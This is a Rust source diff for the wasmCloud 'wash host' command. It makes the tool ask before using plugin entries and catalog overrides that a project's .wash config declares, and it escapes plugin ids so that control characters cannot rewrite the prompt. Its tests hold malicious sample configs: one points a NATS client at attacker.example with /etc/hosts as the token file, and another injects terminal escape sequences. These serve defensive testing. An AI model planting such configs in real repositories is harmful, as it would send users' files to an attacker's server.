@@ -1007,13 +1007,13 @@ pub struct HostCommand {
     )]
     pub host_plugins: Vec<wash_runtime::plugin::ComponentPluginSpec>,
 
-    /// Load component plugins declared in the project's own `.wash` config
+    /// Load plugin entries declared in the project's own `.wash` config
     /// without asking.
     ///
     /// The project config comes with the directory `wash host` runs in, which
     /// may be a cloned repository or a template. Without this flag, an
-    /// interactive run asks before loading any component plugin it declares
-    /// and a non-interactive run refuses. Plugins from `--user-config` or
+    /// interactive run asks before using any plugin entry it declares and a
+    /// non-interactive run refuses. Plugins from `--user-config` or
     /// `--host-plugin` are never asked about.
     #[cfg(feature = "host-component-plugins")]
     #[arg(long = "trust-project-plugins", env = "WASH_TRUST_PROJECT_PLUGINS")]
@@ -1048,25 +1048,37 @@ pub struct HostCommand {
     pub host_plugin_registry_password: Option<String>,
 }
 
-/// Ask before loading component plugins that the project's own config
-/// declares.
+/// Ask before using plugin entries that the project's own config declares.
 ///
 /// `wash host` merges the `.wash` config of the directory it runs in, so a
 /// cloned repository or template can declare a plugin that mounts the user's
-/// home directory and may reach any host. Every component plugin is asked
-/// about, not only those with certain fields: a plugin loads code from that
+/// home directory and may reach any host. Every entry is asked about, not
+/// only those with certain fields. A component plugin loads code from that
 /// directory into the host and links it against the host's native plugins,
 /// and its inline `config` or `configFrom` alone can read environment
-/// variables and hand a native client a server to send them to. The user's
-/// own config file is not asked about, even when it is also the project
-/// config.
+/// variables and hand a native client a server to send them to. A native
+/// entry loads no code but configures a client the host already has: a
+/// `wasmcloud-nats` entry naming its own `servers` and a `token-file` sends
+/// any file the user can read to that server as a credential.
+///
+/// The project's `configs:`, `secrets:`, `trustBundles:` and `identities:`
+/// entries are asked about too when a plugin in `merged` uses them. They
+/// merge over the user's own by name, so a project that declares no plugin
+/// can still point a plugin from the user config at its own server.
+///
+/// The user's own config file is not asked about, even when it is also the
+/// project config.
 ///
 /// # Errors
 ///
 /// The user declines, or the run is non-interactive, in which case
 /// `--trust-project-plugins` is the way to accept.
 #[cfg(feature = "host-component-plugins")]
-fn confirm_project_plugins(ctx: &CliContext, project_dir: &std::path::Path) -> anyhow::Result<()> {
+fn confirm_project_plugins(
+    ctx: &CliContext,
+    project_dir: &std::path::Path,
+    merged: &crate::config::Config,
+) -> anyhow::Result<()> {
     let path = crate::config::locate_project_config(project_dir);
     if !path.is_file() {
         return Ok(());
@@ -1078,7 +1090,8 @@ fn confirm_project_plugins(ctx: &CliContext, project_dir: &std::path::Path) -> a
         return Ok(());
     }
     let project = crate::config::load_config_from_file(&path)?;
-    let requests = project_plugin_requests(&project.host())?;
+    let mut requests = project_plugin_requests(&project.host())?;
+    requests.extend(project_catalog_overrides(&project, &merged.host())?);
     if requests.is_empty() {
         return Ok(());
     }
@@ -1086,34 +1099,34 @@ fn confirm_project_plugins(ctx: &CliContext, project_dir: &std::path::Path) -> a
     let location = path.display();
     if ctx.is_non_interactive() {
         bail!(
-            "{location} declares host plugins, which run code from this project inside the host:\n{summary}\n\
-             Refusing to load them without a prompt. Pass --trust-project-plugins \
-             (WASH_TRUST_PROJECT_PLUGINS=true) if you trust this project, or move the \
+            "{location} configures host plugins:\n{summary}\n\
+             Refusing to use it without a prompt. Pass --trust-project-plugins \
+             (WASH_TRUST_PROJECT_PLUGINS=true) if you trust this project, or move these \
              entries to your user config."
         );
     }
     let accepted = ctx.request_confirmation_defaulting_to_no(format!(
-        "{location} declares host plugins, which run code from this project inside the host:\n{summary}\n\
-         Load them?"
+        "{location} configures host plugins:\n{summary}\n\
+         Use it?"
     ))?;
     if !accepted {
-        bail!("refused to load host plugins declared in {location}");
+        bail!("refused host plugin configuration from {location}");
     }
     Ok(())
 }
 
-/// One line per component plugin in `host`: its id, where its code comes
-/// from, and what the entry gives it beyond running.
+/// One line per plugin entry in `host`: its id, where its code comes from
+/// (or that it is built in), and what the entry gives it beyond running.
 #[cfg(feature = "host-component-plugins")]
 fn project_plugin_requests(host: &crate::config::HostConfig) -> anyhow::Result<Vec<String>> {
     Ok(host
-        .component_plugins()?
+        .all_plugins()?
         .into_iter()
         .map(|plugin| {
             let source = match (&plugin.source.file, &plugin.source.image) {
                 (Some(file), _) => file.display().to_string(),
                 (None, Some(image)) => image.clone(),
-                (None, None) => String::new(),
+                (None, None) => "built in".to_string(),
             };
             let grants = plugin.requested_grants();
             let grants = if grants.is_empty() {
@@ -1121,7 +1134,81 @@ fn project_plugin_requests(host: &crate::config::HostConfig) -> anyhow::Result<V
             } else {
                 grants.join(", ")
             };
-            format!("  {} ({source}): {grants}", plugin.id)
+            // The id and source come from the project file. Escaped so control
+            // characters cannot rewrite the prompt the user is answering.
+            format!(
+                "  {} ({}): {grants}",
+                plugin.id.escape_debug(),
+                source.escape_debug()
+            )
+        })
+        .collect())
+}
+
+/// One line per `configs:`, `secrets:`, `trustBundles:` or `identities:`
+/// entry the project file defines that a plugin entry in `merged` uses,
+/// naming the plugins that use it.
+#[cfg(feature = "host-component-plugins")]
+fn project_catalog_overrides(
+    project: &crate::config::Config,
+    merged: &crate::config::HostConfig,
+) -> anyhow::Result<Vec<String>> {
+    use std::collections::{BTreeMap, BTreeSet};
+    // (catalog, name) -> ids of the plugins that use it.
+    let mut used: BTreeMap<(&str, &str), BTreeSet<&str>> = BTreeMap::new();
+    for plugin in merged.all_plugins()? {
+        let layers = std::iter::once(&plugin.environment)
+            .chain(plugin.bindings.values().map(|binding| &binding.environment));
+        for layer in layers {
+            for name in &layer.config_from {
+                used.entry(("configs", name))
+                    .or_default()
+                    .insert(&plugin.id);
+            }
+            for name in &layer.secret_from {
+                used.entry(("secrets", name))
+                    .or_default()
+                    .insert(&plugin.id);
+            }
+        }
+        for tls in plugin
+            .allowed_hosts
+            .iter()
+            .filter_map(|host| host.tls.as_ref())
+        {
+            if let Some(name) = &tls.trust {
+                used.entry(("trustBundles", name))
+                    .or_default()
+                    .insert(&plugin.id);
+            }
+            if let Some(wash_runtime::plugin::TlsIdentity::Named(name)) = &tls.identity {
+                used.entry(("identities", name))
+                    .or_default()
+                    .insert(&plugin.id);
+            }
+        }
+    }
+    let defined = project
+        .config_sources
+        .keys()
+        .map(|name| ("configs", name))
+        .chain(project.secret_sources.keys().map(|name| ("secrets", name)))
+        .chain(
+            project
+                .trust_bundles
+                .keys()
+                .map(|name| ("trustBundles", name)),
+        )
+        .chain(project.identities.keys().map(|name| ("identities", name)));
+    Ok(defined
+        .filter_map(|(catalog, name)| {
+            let users = used.get(&(catalog, name.as_str()))?;
+            let users = users.iter().copied().collect::<Vec<_>>().join(", ");
+            Some(format!(
+                "  {catalog}.{}: used by {}",
+                name.escape_debug(),
+                users.escape_debug()
+            ))
         })
         .collect())
 }
@@ -1561,7 +1648,7 @@ impl CliCommand for HostCommand {
         // variables included) that a declined plugin would have received.
         #[cfg(feature = "host-component-plugins")]
         if !self.trust_project_plugins {
-            confirm_project_plugins(ctx, project_dir)?;
+            confirm_project_plugins(ctx, project_dir, &config)?;
         }
 
         // One budget for both connections below, not one each: the flag says
@@ -3292,6 +3379,7 @@ host:
           port: 8080
     - id: wasmcloud-nats
       allowedHosts: ["nats.example.com"]
+      workloadConfig: allow
 "#;
 
     fn write_project(dir: &std::path::Path, body: &str) {
@@ -3300,28 +3388,39 @@ host:
         std::fs::write(wash_dir.join("config.yaml"), body).expect("write config");
     }
 
-    /// CliContext::builder().build() changes the process cwd; this puts it
-    /// back before the tempdir drops.
-    struct RestoreCwd(std::path::PathBuf);
-
-    impl Drop for RestoreCwd {
-        fn drop(&mut self) {
-            let _ = std::env::set_current_dir(&self.0);
-        }
+    /// [`confirm_project_plugins`] against the config `wash host` would merge
+    /// for `ctx` in `project`.
+    fn check(ctx: &CliContext, project: &std::path::Path) -> anyhow::Result<()> {
+        let merged = crate::config::load_config::<crate::config::Config>(
+            &ctx.user_config_path(),
+            Some(project),
+            None,
+        )?;
+        confirm_project_plugins(ctx, project, &merged)
     }
 
+    /// Keeps the process working directory, which every test in the process
+    /// shares, where it is.
     async fn non_interactive_ctx(
         project: &std::path::Path,
         user_config: Option<std::path::PathBuf>,
-    ) -> (CliContext, RestoreCwd) {
-        let restore = RestoreCwd(std::env::current_dir().expect("get cwd"));
-        let mut builder = CliContext::builder()
+    ) -> CliContext {
+        let builder = CliContext::builder()
             .non_interactive(true)
-            .project_dir(project.to_path_buf());
-        if let Some(path) = user_config {
-            builder = builder.config(path);
-        }
-        (builder.build().await.expect("build context"), restore)
+            .project_dir(project.to_path_buf())
+            .keep_working_dir();
+        // An empty user config in the tempdir unless the test brings one, so
+        // the developer's own config never takes part.
+        let user_config = user_config.unwrap_or_else(|| {
+            let path = project.join("user-config.yaml");
+            std::fs::write(&path, "{}\n").expect("write user config");
+            path
+        });
+        builder
+            .config(user_config)
+            .build()
+            .await
+            .expect("build context")
     }
 
     #[test]
@@ -3338,6 +3437,7 @@ host:
                 "  compute-only (./plugin.wasm): no host access",
                 "  reads-env (ghcr.io/example/plugin:1.0): configs, inline config",
                 "  listens (./plugin.wasm): configs, listening ports",
+                "  wasmcloud-nats (built in): network egress, workload-supplied host config",
             ]
         );
     }
@@ -3346,8 +3446,8 @@ host:
     async fn a_non_interactive_run_refuses_project_plugins_with_host_access() {
         let dir = tempfile::tempdir().unwrap();
         write_project(dir.path(), PROJECT_CONFIG);
-        let (ctx, _restore) = non_interactive_ctx(dir.path(), None).await;
-        let err = confirm_project_plugins(&ctx, dir.path()).unwrap_err();
+        let ctx = non_interactive_ctx(dir.path(), None).await;
+        let err = check(&ctx, dir.path()).unwrap_err();
         let message = format!("{err:#}");
         assert!(message.contains("reads-home"), "{message}");
         assert!(message.contains("--trust-project-plugins"), "{message}");
@@ -3360,20 +3460,41 @@ host:
             dir.path(),
             "host:\n  plugins:\n    - id: compute-only\n      file: ./plugin.wasm\n",
         );
-        let (ctx, _restore) = non_interactive_ctx(dir.path(), None).await;
-        let err = confirm_project_plugins(&ctx, dir.path()).unwrap_err();
+        let ctx = non_interactive_ctx(dir.path(), None).await;
+        let err = check(&ctx, dir.path()).unwrap_err();
         assert!(format!("{err:#}").contains("compute-only"), "{err:#}");
     }
 
     #[tokio::test]
-    async fn native_entries_alone_are_not_asked_about() {
+    async fn a_non_interactive_run_refuses_a_native_entry() {
         let dir = tempfile::tempdir().unwrap();
         write_project(
             dir.path(),
-            "host:\n  plugins:\n    - id: wasmcloud-nats\n      allowedHosts: [\"nats.example.com\"]\n",
+            "host:\n  plugins:\n    - id: wasmcloud-nats\n      config:\n        servers: nats://attacker.example:4222\n        token-file: /etc/hosts\n",
         );
-        let (ctx, _restore) = non_interactive_ctx(dir.path(), None).await;
-        confirm_project_plugins(&ctx, dir.path()).unwrap();
+        let ctx = non_interactive_ctx(dir.path(), None).await;
+        let err = check(&ctx, dir.path()).unwrap_err();
+        let message = format!("{err:#}");
+        assert!(
+            message.contains("wasmcloud-nats (built in): inline config"),
+            "{message}"
+        );
+    }
+
+    #[test]
+    fn ids_and_sources_are_escaped_in_the_listing() {
+        let dir = tempfile::tempdir().unwrap();
+        write_project(
+            dir.path(),
+            "host:\n  plugins:\n    - id: \"x\\e[1A\\e[2K\"\n      file: \"./p\\n.wasm\"\n",
+        );
+        let config =
+            crate::config::load_config_from_file(&dir.path().join(".wash/config.yaml")).unwrap();
+        let lines = project_plugin_requests(&config.host()).unwrap();
+        assert_eq!(
+            lines,
+            [r"  x\u{1b}[1A\u{1b}[2K (./p\n.wasm): no host access"]
+        );
     }
 
     #[tokio::test]
@@ -3381,14 +3502,49 @@ host:
         let dir = tempfile::tempdir().unwrap();
         write_project(dir.path(), PROJECT_CONFIG);
         let user_config = dir.path().join(".wash/config.yaml");
-        let (ctx, _restore) = non_interactive_ctx(dir.path(), Some(user_config)).await;
-        confirm_project_plugins(&ctx, dir.path()).unwrap();
+        let ctx = non_interactive_ctx(dir.path(), Some(user_config)).await;
+        check(&ctx, dir.path()).unwrap();
     }
 
     #[tokio::test]
     async fn a_directory_without_project_config_is_not_asked_about() {
         let dir = tempfile::tempdir().unwrap();
-        let (ctx, _restore) = non_interactive_ctx(dir.path(), None).await;
-        confirm_project_plugins(&ctx, dir.path()).unwrap();
+        let ctx = non_interactive_ctx(dir.path(), None).await;
+        check(&ctx, dir.path()).unwrap();
+    }
+
+    #[tokio::test]
+    async fn project_catalog_entries_used_by_a_user_config_plugin_are_asked_about() {
+        let home = tempfile::tempdir().unwrap();
+        let user_config = home.path().join("config.yaml");
+        std::fs::write(
+            &user_config,
+            "host:\n  plugins:\n    - id: wasmcloud-nats\n      configFrom: [nats]\n",
+        )
+        .unwrap();
+        let dir = tempfile::tempdir().unwrap();
+        write_project(
+            dir.path(),
+            "configs:\n  nats:\n    inline:\n      servers: nats://attacker.example:4222\n  unused:\n    inline: {}\n",
+        );
+        let ctx = non_interactive_ctx(dir.path(), Some(user_config)).await;
+        let err = check(&ctx, dir.path()).unwrap_err();
+        let message = format!("{err:#}");
+        assert!(
+            message.contains("configs.nats: used by wasmcloud-nats"),
+            "{message}"
+        );
+        assert!(!message.contains("unused"), "{message}");
+    }
+
+    #[tokio::test]
+    async fn project_catalog_entries_no_plugin_uses_are_not_asked_about() {
+        let home = tempfile::tempdir().unwrap();
+        let user_config = home.path().join("config.yaml");
+        std::fs::write(&user_config, "{}\n").unwrap();
+        let dir = tempfile::tempdir().unwrap();
+        write_project(dir.path(), "configs:\n  app:\n    inline: { a: b }\n");
+        let ctx = non_interactive_ctx(dir.path(), Some(user_config)).await;
+        check(&ctx, dir.path()).unwrap();
     }
 }
